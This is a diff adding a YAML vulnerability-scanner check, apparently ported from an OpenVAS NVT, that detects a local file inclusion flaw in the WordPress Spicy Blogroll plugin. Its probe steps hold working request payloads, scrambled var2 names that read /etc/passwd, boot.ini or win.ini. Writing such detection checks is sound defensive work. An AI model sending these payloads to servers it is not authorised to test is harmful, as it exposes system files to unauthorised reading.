@@ -1,0 +1,146 @@
+# WordPress Spicy Blogroll plugin <= 1.0.0 — local file inclusion through the "var2" parameter (no CVE)
+#
+# wp-content/plugins/spicy-blogroll/spicy-blogroll-ajax.php?var2=<scrambled name> reads a local file: the
+# plugin unscrambles the name (a letter-shift encoding of a traversal path) and includes the result.
+#
+# Detection (QoD 75, category file-read): the plugin script must exist (any HTTP answer other than 404 in the
+# web root, /wordpress or /wp). Four scrambled names that decode to /etc/passwd or boot.ini / win.ini style paths
+# are requested; a passwd entry (root:...:0:0/1) or a boot.ini / win.ini marker in the reply is a hit. Control: a
+# random scrambled-looking name must NOT return file content, so a server that answers every request
+# with file content is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_wp_spicy_blogroll_file_incl_vuln.nasl (GPL-2.0-only).
+# Improvement: random-name control request.
+uid: 968e1999-be85-4b67-b2a3-1b42f50e22b3
+name: "WordPress Spicy Blogroll plugin var2 local file inclusion"
+description: |
+  The spicy-blogroll-ajax.php script of the Spicy Blogroll plugin for WordPress reads a local file whose
+  (scrambled) name is given in the var2 request parameter, so a remote attacker can read files of the server.
+
+  The test checks that the plugin script is present, requests it with four scrambled names that point at
+  system files and reports the server when file content (a passwd entry, or boot.ini / win.ini markers) comes
+  back, while a request with a random name returns none. Only world-readable files are read; nothing is
+  changed on the target.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, spicy-blogroll, wordpress-plugin, local-file-inclusion, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ab: "CG-" + rand_hex(6) }
+    store_as: g
+
+  - id: init-h
+    action: set_var
+    var_name: h
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/wp"]
+
+  - id: init-p1
+    action: set_var
+    var_name: p1
+    var_value: {connected: false, banner: ""}
+
+  - id: init-p2
+    action: set_var
+    var_name: p2
+    var_value: {connected: false, banner: ""}
+
+  - id: init-p3
+    action: set_var
+    var_name: p3
+    var_value: {connected: false, banner: ""}
+
+  - id: init-p4
+    action: set_var
+    var_name: p4
+    var_value: {connected: false, banner: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: landing
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/spicy-blogroll/spicy-blogroll-ajax.php HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: h
+
+  - id: probe-1
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/spicy-blogroll/spicy-blogroll-ajax.php?var2=CG-grec-r_uqjyb HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "h.connected == true && type_of(h.banner) == \"string\" && h.banner.starts_with(\"HTTP/1.\") && !h.banner.starts_with(\"HTTP/1.0 404\") && !h.banner.starts_with(\"HTTP/1.1 404\")"
+    timeout_secs: 10
+    store_as: p1
+
+  - id: probe-2
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/spicy-blogroll/spicy-blogroll-ajax.php?var2=CG-dmqmr0gpgc HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "h.connected == true && type_of(h.banner) == \"string\" && h.banner.starts_with(\"HTTP/1.\") && !h.banner.starts_with(\"HTTP/1.0 404\") && !h.banner.starts_with(\"HTTP/1.1 404\")"
+    timeout_secs: 10
+    store_as: p2
+
+  - id: probe-3
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/spicy-blogroll/spicy-blogroll-ajax.php?var2=CG-ygpulv-ygap,klkk HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "h.connected == true && type_of(h.banner) == \"string\" && h.banner.starts_with(\"HTTP/1.\") && !h.banner.starts_with(\"HTTP/1.0 404\") && !h.banner.starts_with(\"HTTP/1.1 404\")"
+    timeout_secs: 10
+    store_as: p3
+
+  - id: probe-4
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/spicy-blogroll/spicy-blogroll-ajax.php?var2=CG-ygpxbquu-tygp,kalk HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "h.connected == true && type_of(h.banner) == \"string\" && h.banner.starts_with(\"HTTP/1.\") && !h.banner.starts_with(\"HTTP/1.0 404\") && !h.banner.starts_with(\"HTTP/1.1 404\")"
+    timeout_secs: 10
+    store_as: p4
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/spicy-blogroll/spicy-blogroll-ajax.php?var2={{g.ab}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "h.connected == true && type_of(h.banner) == \"string\" && h.banner.starts_with(\"HTTP/1.\") && !h.banner.starts_with(\"HTTP/1.0 404\") && !h.banner.starts_with(\"HTTP/1.1 404\")"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let bs = [p1.banner, p2.banner, p3.banner, p4.banner];
+      let hit = false;
+      for b in bs {
+        if type_of(b) == "string" && b.starts_with("HTTP/1.") && (egrep("root:[^:]*:0:[01]:", b) != "" || b.contains("[boot loader]") || b.contains("; for 16-bit app support")) { hit = true; }
+      }
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let ctl_dirty = egrep("root:[^:]*:0:[01]:", cb) != "" || cb.contains("[boot loader]") || cb.contains("; for 16-bit app support");
+      #{ hit: hit && c.connected == true && !ctl_dirty }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "WordPress Spicy Blogroll plugin var2 local file inclusion"
+        description: "The plugin returned the content of a local system file selected through the var2 parameter, while a request with a random name returned none."
+        remediation: "Remove or update the Spicy Blogroll plugin (spicy-blogroll) and do not expose the installation to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/wp-content/plugins/spicy-blogroll/spicy-blogroll-ajax.php?var2=<scrambled system file name> returned the file content"
+      stop: true
